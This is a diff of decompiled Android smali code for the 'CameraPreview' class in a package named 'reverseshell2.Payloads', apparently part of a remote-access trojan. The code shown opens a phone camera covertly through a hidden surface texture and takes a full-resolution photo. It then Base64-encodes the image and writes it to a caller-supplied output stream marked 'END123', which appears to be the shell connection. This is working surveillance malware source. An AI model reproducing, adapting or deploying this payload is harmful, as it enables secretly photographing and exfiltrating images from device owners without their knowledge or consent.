@@ -4,351 +4,422 @@
 
 
 # static fields
-.field static TAG:Ljava/lang/String;
+.field static TAG:Ljava/lang/String; = "cameraPreviewClass"
 
 
 # instance fields
 .field private camera:Landroid/hardware/Camera;
 
-.field private context:Landroid/content/Context;
+.field private final context:Landroid/content/Context;
 
 .field private out:Ljava/io/OutputStream;
 
 
 # direct methods
-.method static constructor <clinit>()V
-    .locals 1
-
-    .line 22
-    const-string v0, "cameraPreviewClass"
-
-    sput-object v0, Lcom/example/reverseshell2/Payloads/CameraPreview;->TAG:Ljava/lang/String;
-
-    return-void
-.end method
-
-.method public constructor <init>(Landroid/content/Context;)V
-    .locals 1
-    .param p1, "context"    # Landroid/content/Context;
-
-    .line 24
-    invoke-direct {p0}, Ljava/lang/Object;-><init>()V
-
-    .line 26
-    :try_start_0
-    iput-object p1, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->context:Landroid/content/Context;
-    :try_end_0
-    .catch Ljava/lang/Exception; {:try_start_0 .. :try_end_0} :catch_0
-
-    .line 29
-    goto :goto_0
-
-    .line 27
-    :catch_0
-    move-exception v0
-
-    .line 28
-    .local v0, "e":Ljava/lang/Exception;
-    invoke-virtual {v0}, Ljava/lang/Exception;->printStackTrace()V
-
-    .line 30
-    .end local v0    # "e":Ljava/lang/Exception;
-    :goto_0
-    return-void
-.end method
-
-.method static synthetic access$000(Lcom/example/reverseshell2/Payloads/CameraPreview;)V
+.method public static synthetic $r8$lambda$UiPsommufNPG4pX2VXXofyyvl0A(Lcom/example/reverseshell2/Payloads/CameraPreview;Ljava/lang/String;)V
     .locals 0
-    .param p0, "x0"    # Lcom/example/reverseshell2/Payloads/CameraPreview;
 
-    .line 18
+    invoke-direct {p0, p1}, Lcom/example/reverseshell2/Payloads/CameraPreview;->lambda$sendPhoto$1(Ljava/lang/String;)V
+
+    return-void
+.end method
+
+.method public static synthetic $r8$lambda$ci2fWui5s0-uxIYW6Lo4QPl6G4w(Lcom/example/reverseshell2/Payloads/CameraPreview;Ljava/lang/String;)V
+    .locals 0
+
+    invoke-direct {p0, p1}, Lcom/example/reverseshell2/Payloads/CameraPreview;->lambda$writeError$0(Ljava/lang/String;)V
+
+    return-void
+.end method
+
+.method static bridge synthetic -$$Nest$mreleaseCamera(Lcom/example/reverseshell2/Payloads/CameraPreview;)V
+    .locals 0
+
     invoke-direct {p0}, Lcom/example/reverseshell2/Payloads/CameraPreview;->releaseCamera()V
 
     return-void
 .end method
 
-.method static synthetic access$100(Lcom/example/reverseshell2/Payloads/CameraPreview;[B)V
+.method static bridge synthetic -$$Nest$msendPhoto(Lcom/example/reverseshell2/Payloads/CameraPreview;[B)V
     .locals 0
-    .param p0, "x0"    # Lcom/example/reverseshell2/Payloads/CameraPreview;
-    .param p1, "x1"    # [B
 
-    .line 18
     invoke-direct {p0, p1}, Lcom/example/reverseshell2/Payloads/CameraPreview;->sendPhoto([B)V
 
     return-void
 .end method
 
-.method static synthetic access$200(Lcom/example/reverseshell2/Payloads/CameraPreview;)Ljava/io/OutputStream;
-    .locals 1
-    .param p0, "x0"    # Lcom/example/reverseshell2/Payloads/CameraPreview;
+.method static constructor <clinit>()V
+    .locals 0
 
-    .line 18
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->out:Ljava/io/OutputStream;
+    return-void
+.end method
 
-    return-object v0
+.method public constructor <init>(Landroid/content/Context;)V
+    .locals 0
+
+    .line 22
+    invoke-direct {p0}, Ljava/lang/Object;-><init>()V
+
+    .line 23
+    iput-object p1, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->context:Landroid/content/Context;
+
+    return-void
+.end method
+
+.method private synthetic lambda$sendPhoto$1(Ljava/lang/String;)V
+    .locals 2
+
+    .line 85
+    const-string v0, "UTF-8"
+
+    :try_start_0
+    iget-object v1, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->out:Ljava/io/OutputStream;
+
+    invoke-virtual {p1, v0}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+
+    move-result-object p1
+
+    invoke-virtual {v1, p1}, Ljava/io/OutputStream;->write([B)V
+
+    .line 86
+    iget-object p1, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->out:Ljava/io/OutputStream;
+
+    const-string v1, "END123\n"
+
+    invoke-virtual {v1, v0}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+
+    move-result-object v0
+
+    invoke-virtual {p1, v0}, Ljava/io/OutputStream;->write([B)V
+    :try_end_0
+    .catch Ljava/lang/Exception; {:try_start_0 .. :try_end_0} :catch_0
+
+    return-void
+
+    :catch_0
+    move-exception p1
+
+    .line 88
+    sget-object v0, Lcom/example/reverseshell2/Payloads/CameraPreview;->TAG:Ljava/lang/String;
+
+    invoke-virtual {p1}, Ljava/lang/Exception;->getMessage()Ljava/lang/String;
+
+    move-result-object p1
+
+    invoke-static {p1}, Ljava/lang/String;->valueOf(Ljava/lang/Object;)Ljava/lang/String;
+
+    move-result-object p1
+
+    invoke-static {v0, p1}, Landroid/util/Log;->e(Ljava/lang/String;Ljava/lang/String;)I
+
+    return-void
+.end method
+
+.method private synthetic lambda$writeError$0(Ljava/lang/String;)V
+    .locals 2
+
+    .line 68
+    const-string v0, "UTF-8"
+
+    :try_start_0
+    iget-object v1, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->out:Ljava/io/OutputStream;
+
+    invoke-virtual {p1, v0}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+
+    move-result-object p1
+
+    invoke-virtual {v1, p1}, Ljava/io/OutputStream;->write([B)V
+
+    .line 69
+    iget-object p1, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->out:Ljava/io/OutputStream;
+
+    const-string v1, "END123\n"
+
+    invoke-virtual {v1, v0}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+
+    move-result-object v0
+
+    invoke-virtual {p1, v0}, Ljava/io/OutputStream;->write([B)V
+    :try_end_0
+    .catch Ljava/io/IOException; {:try_start_0 .. :try_end_0} :catch_0
+
+    return-void
+
+    :catch_0
+    move-exception p1
+
+    .line 71
+    invoke-virtual {p1}, Ljava/io/IOException;->printStackTrace()V
+
+    return-void
 .end method
 
 .method private releaseCamera()V
     .locals 1
 
-    .line 91
+    .line 94
     iget-object v0, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->camera:Landroid/hardware/Camera;
 
     if-eqz v0, :cond_0
 
-    .line 92
+    .line 96
+    :try_start_0
     invoke-virtual {v0}, Landroid/hardware/Camera;->stopPreview()V
+    :try_end_0
+    .catch Ljava/lang/Exception; {:try_start_0 .. :try_end_0} :catch_0
 
-    .line 93
+    .line 99
+    :catch_0
     iget-object v0, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->camera:Landroid/hardware/Camera;
 
     invoke-virtual {v0}, Landroid/hardware/Camera;->release()V
 
-    .line 94
     const/4 v0, 0x0
 
+    .line 100
     iput-object v0, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->camera:Landroid/hardware/Camera;
 
-    .line 96
     :cond_0
     return-void
 .end method
 
 .method private sendPhoto([B)V
-    .locals 6
-    .param p1, "data"    # [B
+    .locals 4
 
-    .line 70
+    .line 77
     new-instance v0, Ljava/io/ByteArrayOutputStream;
 
     invoke-direct {v0}, Ljava/io/ByteArrayOutputStream;-><init>()V
 
-    .line 71
-    .local v0, "bos":Ljava/io/ByteArrayOutputStream;
+    .line 78
     array-length v1, p1
 
     const/4 v2, 0x0
 
     invoke-static {p1, v2, v1}, Landroid/graphics/BitmapFactory;->decodeByteArray([BII)Landroid/graphics/Bitmap;
 
-    move-result-object v1
+    move-result-object p1
 
-    .line 72
-    .local v1, "bitmap":Landroid/graphics/Bitmap;
-    sget-object v3, Landroid/graphics/Bitmap$CompressFormat;->JPEG:Landroid/graphics/Bitmap$CompressFormat;
+    if-eqz p1, :cond_0
 
-    const/16 v4, 0x50
+    .line 80
+    sget-object v1, Landroid/graphics/Bitmap$CompressFormat;->JPEG:Landroid/graphics/Bitmap$CompressFormat;
 
-    invoke-virtual {v1, v3, v4, v0}, Landroid/graphics/Bitmap;->compress(Landroid/graphics/Bitmap$CompressFormat;ILjava/io/OutputStream;)Z
+    const/16 v3, 0x50
 
-    .line 74
+    invoke-virtual {p1, v1, v3, v0}, Landroid/graphics/Bitmap;->compress(Landroid/graphics/Bitmap$CompressFormat;ILjava/io/OutputStream;)Z
+
+    .line 82
+    :cond_0
     invoke-virtual {v0}, Ljava/io/ByteArrayOutputStream;->toByteArray()[B
 
-    move-result-object v3
+    move-result-object p1
 
-    .line 75
-    .local v3, "byteArr":[B
-    invoke-static {v3, v2}, Landroid/util/Base64;->encodeToString([BI)Ljava/lang/String;
+    invoke-static {p1, v2}, Landroid/util/Base64;->encodeToString([BI)Ljava/lang/String;
 
-    move-result-object v2
+    move-result-object p1
 
-    .line 76
-    .local v2, "encodedImage":Ljava/lang/String;
-    new-instance v4, Ljava/lang/Thread;
+    .line 83
+    new-instance v0, Ljava/lang/Thread;
 
-    new-instance v5, Lcom/example/reverseshell2/Payloads/CameraPreview$2;
+    new-instance v1, Lcom/example/reverseshell2/Payloads/CameraPreview$$ExternalSyntheticLambda0;
 
-    invoke-direct {v5, p0, v2}, Lcom/example/reverseshell2/Payloads/CameraPreview$2;-><init>(Lcom/example/reverseshell2/Payloads/CameraPreview;Ljava/lang/String;)V
+    invoke-direct {v1, p0, p1}, Lcom/example/reverseshell2/Payloads/CameraPreview$$ExternalSyntheticLambda0;-><init>(Lcom/example/reverseshell2/Payloads/CameraPreview;Ljava/lang/String;)V
 
-    invoke-direct {v4, v5}, Ljava/lang/Thread;-><init>(Ljava/lang/Runnable;)V
+    invoke-direct {v0, v1}, Ljava/lang/Thread;-><init>(Ljava/lang/Runnable;)V
 
-    .line 87
-    .local v4, "thread":Ljava/lang/Thread;
-    invoke-virtual {v4}, Ljava/lang/Thread;->start()V
+    .line 90
+    invoke-virtual {v0}, Ljava/lang/Thread;->start()V
 
-    .line 88
+    return-void
+.end method
+
+.method private writeError(Ljava/lang/String;)V
+    .locals 2
+
+    .line 66
+    new-instance v0, Ljava/lang/Thread;
+
+    new-instance v1, Lcom/example/reverseshell2/Payloads/CameraPreview$$ExternalSyntheticLambda1;
+
+    invoke-direct {v1, p0, p1}, Lcom/example/reverseshell2/Payloads/CameraPreview$$ExternalSyntheticLambda1;-><init>(Lcom/example/reverseshell2/Payloads/CameraPreview;Ljava/lang/String;)V
+
+    invoke-direct {v0, v1}, Ljava/lang/Thread;-><init>(Ljava/lang/Runnable;)V
+
+    .line 73
+    invoke-virtual {v0}, Ljava/lang/Thread;->start()V
+
     return-void
 .end method
 
 
 # virtual methods
 .method public startUp(ILjava/io/OutputStream;)V
-    .locals 7
-    .param p1, "cameraID"    # I
-    .param p2, "outputStream"    # Ljava/io/OutputStream;
+    .locals 5
 
-    .line 33
+    .line 28
+    const-string v0, "\n"
+
+    const-string v1, "Unable to open camera "
+
     iput-object p2, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->out:Ljava/io/OutputStream;
 
-    .line 35
+    .line 30
     :try_start_0
     invoke-static {p1}, Landroid/hardware/Camera;->open(I)Landroid/hardware/Camera;
 
-    move-result-object v0
+    move-result-object p2
 
-    iput-object v0, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->camera:Landroid/hardware/Camera;
+    iput-object p2, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->camera:Landroid/hardware/Camera;
     :try_end_0
-    .catch Ljava/lang/RuntimeException; {:try_start_0 .. :try_end_0} :catch_0
+    .catch Ljava/lang/RuntimeException; {:try_start_0 .. :try_end_0} :catch_1
 
-    .line 43
-    goto :goto_0
-
-    .line 36
-    :catch_0
-    move-exception v0
+    if-nez p2, :cond_0
 
     .line 37
-    .local v0, "e":Ljava/lang/RuntimeException;
-    invoke-virtual {v0}, Ljava/lang/RuntimeException;->printStackTrace()V
+    new-instance p2, Ljava/lang/StringBuilder;
 
-    .line 39
-    :try_start_1
-    iget-object v1, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->out:Ljava/io/OutputStream;
+    invoke-direct {p2, v1}, Ljava/lang/StringBuilder;-><init>(Ljava/lang/String;)V
 
-    const-string v2, "END123\n"
+    invoke-virtual {p2, p1}, Ljava/lang/StringBuilder;->append(I)Ljava/lang/StringBuilder;
 
-    const-string v3, "UTF-8"
+    invoke-virtual {p2, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
 
-    invoke-virtual {v2, v3}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+    invoke-virtual {p2}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
 
-    move-result-object v2
+    move-result-object p1
 
-    invoke-virtual {v1, v2}, Ljava/io/OutputStream;->write([B)V
-    :try_end_1
-    .catch Ljava/io/IOException; {:try_start_1 .. :try_end_1} :catch_1
+    invoke-direct {p0, p1}, Lcom/example/reverseshell2/Payloads/CameraPreview;->writeError(Ljava/lang/String;)V
 
-    .line 42
-    goto :goto_0
-
-    .line 40
-    :catch_1
-    move-exception v1
+    return-void
 
     .line 41
-    .local v1, "ex":Ljava/io/IOException;
-    invoke-virtual {v1}, Ljava/io/IOException;->printStackTrace()V
+    :cond_0
+    :try_start_1
+    invoke-virtual {p2}, Landroid/hardware/Camera;->getParameters()Landroid/hardware/Camera$Parameters;
 
-    .line 44
-    .end local v0    # "e":Ljava/lang/RuntimeException;
-    .end local v1    # "ex":Ljava/io/IOException;
-    :goto_0
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->camera:Landroid/hardware/Camera;
+    move-result-object p1
 
-    invoke-virtual {v0}, Landroid/hardware/Camera;->getParameters()Landroid/hardware/Camera$Parameters;
+    .line 42
+    invoke-virtual {p1}, Landroid/hardware/Camera$Parameters;->getSupportedPictureSizes()Ljava/util/List;
 
-    move-result-object v0
+    move-result-object p2
 
-    .line 45
-    .local v0, "parameters":Landroid/hardware/Camera$Parameters;
-    invoke-virtual {v0}, Landroid/hardware/Camera$Parameters;->getSupportedPictureSizes()Ljava/util/List;
+    const/4 v0, 0x0
+
+    .line 43
+    invoke-interface {p2, v0}, Ljava/util/List;->get(I)Ljava/lang/Object;
 
     move-result-object v1
 
-    .line 46
-    .local v1, "allSizes":Ljava/util/List;, "Ljava/util/List<Landroid/hardware/Camera$Size;>;"
-    const/4 v2, 0x0
+    check-cast v1, Landroid/hardware/Camera$Size;
 
-    invoke-interface {v1, v2}, Ljava/util/List;->get(I)Ljava/lang/Object;
+    move v2, v0
+
+    .line 44
+    :goto_0
+    invoke-interface {p2}, Ljava/util/List;->size()I
+
+    move-result v3
+
+    if-ge v2, v3, :cond_2
+
+    .line 45
+    invoke-interface {p2, v2}, Ljava/util/List;->get(I)Ljava/lang/Object;
 
     move-result-object v3
 
     check-cast v3, Landroid/hardware/Camera$Size;
 
-    .line 47
-    .local v3, "size":Landroid/hardware/Camera$Size;
-    const/4 v4, 0x0
+    iget v3, v3, Landroid/hardware/Camera$Size;->width:I
 
-    .local v4, "i":I
-    :goto_1
-    invoke-interface {v1}, Ljava/util/List;->size()I
+    iget v4, v1, Landroid/hardware/Camera$Size;->width:I
 
-    move-result v5
+    if-le v3, v4, :cond_1
 
-    if-ge v4, v5, :cond_1
+    .line 46
+    invoke-interface {p2, v2}, Ljava/util/List;->get(I)Ljava/lang/Object;
 
-    .line 48
-    invoke-interface {v1, v4}, Ljava/util/List;->get(I)Ljava/lang/Object;
+    move-result-object v1
 
-    move-result-object v5
+    check-cast v1, Landroid/hardware/Camera$Size;
 
-    check-cast v5, Landroid/hardware/Camera$Size;
+    :cond_1
+    add-int/lit8 v2, v2, 0x1
 
-    iget v5, v5, Landroid/hardware/Camera$Size;->width:I
-
-    iget v6, v3, Landroid/hardware/Camera$Size;->width:I
-
-    if-le v5, v6, :cond_0
+    goto :goto_0
 
     .line 49
-    invoke-interface {v1, v4}, Ljava/util/List;->get(I)Ljava/lang/Object;
+    :cond_2
+    iget p2, v1, Landroid/hardware/Camera$Size;->width:I
 
-    move-result-object v5
+    iget v1, v1, Landroid/hardware/Camera$Size;->height:I
 
-    move-object v3, v5
+    invoke-virtual {p1, p2, v1}, Landroid/hardware/Camera$Parameters;->setPictureSize(II)V
 
-    check-cast v3, Landroid/hardware/Camera$Size;
+    .line 50
+    iget-object p2, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->camera:Landroid/hardware/Camera;
 
-    .line 47
-    :cond_0
-    add-int/lit8 v4, v4, 0x1
+    invoke-virtual {p2, p1}, Landroid/hardware/Camera;->setParameters(Landroid/hardware/Camera$Parameters;)V
+
+    .line 51
+    iget-object p1, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->camera:Landroid/hardware/Camera;
+
+    new-instance p2, Landroid/graphics/SurfaceTexture;
+
+    invoke-direct {p2, v0}, Landroid/graphics/SurfaceTexture;-><init>(I)V
+
+    invoke-virtual {p1, p2}, Landroid/hardware/Camera;->setPreviewTexture(Landroid/graphics/SurfaceTexture;)V
+
+    .line 52
+    iget-object p1, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->camera:Landroid/hardware/Camera;
+
+    invoke-virtual {p1}, Landroid/hardware/Camera;->startPreview()V
+    :try_end_1
+    .catch Ljava/lang/Exception; {:try_start_1 .. :try_end_1} :catch_0
 
     goto :goto_1
 
-    .line 52
-    .end local v4    # "i":I
-    :cond_1
-    iget v4, v3, Landroid/hardware/Camera$Size;->width:I
+    :catch_0
+    move-exception p1
 
-    iget v5, v3, Landroid/hardware/Camera$Size;->height:I
-
-    invoke-virtual {v0, v4, v5}, Landroid/hardware/Camera$Parameters;->setPictureSize(II)V
-
-    .line 53
-    iget-object v4, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->camera:Landroid/hardware/Camera;
-
-    invoke-virtual {v4, v0}, Landroid/hardware/Camera;->setParameters(Landroid/hardware/Camera$Parameters;)V
-
-    .line 55
-    :try_start_2
-    iget-object v4, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->camera:Landroid/hardware/Camera;
-
-    new-instance v5, Landroid/graphics/SurfaceTexture;
-
-    invoke-direct {v5, v2}, Landroid/graphics/SurfaceTexture;-><init>(I)V
-
-    invoke-virtual {v4, v5}, Landroid/hardware/Camera;->setPreviewTexture(Landroid/graphics/SurfaceTexture;)V
+    .line 54
+    invoke-virtual {p1}, Ljava/lang/Exception;->printStackTrace()V
 
     .line 56
-    iget-object v2, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->camera:Landroid/hardware/Camera;
+    :goto_1
+    iget-object p1, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->camera:Landroid/hardware/Camera;
 
-    invoke-virtual {v2}, Landroid/hardware/Camera;->startPreview()V
-    :try_end_2
-    .catch Ljava/lang/Exception; {:try_start_2 .. :try_end_2} :catch_2
+    new-instance p2, Lcom/example/reverseshell2/Payloads/CameraPreview$1;
 
-    .line 59
-    goto :goto_2
+    invoke-direct {p2, p0}, Lcom/example/reverseshell2/Payloads/CameraPreview$1;-><init>(Lcom/example/reverseshell2/Payloads/CameraPreview;)V
 
-    .line 57
-    :catch_2
-    move-exception v2
+    const/4 v0, 0x0
 
-    .line 58
-    .local v2, "e":Ljava/lang/Exception;
-    invoke-virtual {v2}, Ljava/lang/Exception;->printStackTrace()V
+    invoke-virtual {p1, v0, v0, p2}, Landroid/hardware/Camera;->takePicture(Landroid/hardware/Camera$ShutterCallback;Landroid/hardware/Camera$PictureCallback;Landroid/hardware/Camera$PictureCallback;)V
 
-    .line 60
-    .end local v2    # "e":Ljava/lang/Exception;
-    :goto_2
-    iget-object v2, p0, Lcom/example/reverseshell2/Payloads/CameraPreview;->camera:Landroid/hardware/Camera;
+    return-void
 
-    new-instance v4, Lcom/example/reverseshell2/Payloads/CameraPreview$1;
+    :catch_1
+    move-exception p2
 
-    invoke-direct {v4, p0}, Lcom/example/reverseshell2/Payloads/CameraPreview$1;-><init>(Lcom/example/reverseshell2/Payloads/CameraPreview;)V
+    .line 32
+    invoke-virtual {p2}, Ljava/lang/RuntimeException;->printStackTrace()V
 
-    const/4 v5, 0x0
+    .line 33
+    new-instance p2, Ljava/lang/StringBuilder;
 
-    invoke-virtual {v2, v5, v5, v4}, Landroid/hardware/Camera;->takePicture(Landroid/hardware/Camera$ShutterCallback;Landroid/hardware/Camera$PictureCallback;Landroid/hardware/Camera$PictureCallback;)V
+    invoke-direct {p2, v1}, Ljava/lang/StringBuilder;-><init>(Ljava/lang/String;)V
 
-    .line 67
+    invoke-virtual {p2, p1}, Ljava/lang/StringBuilder;->append(I)Ljava/lang/StringBuilder;
+
+    invoke-virtual {p2, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    invoke-virtual {p2}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
+
+    move-result-object p1
+
+    invoke-direct {p0, p1}, Lcom/example/reverseshell2/Payloads/CameraPreview;->writeError(Ljava/lang/String;)V
+
     return-void
 .end method
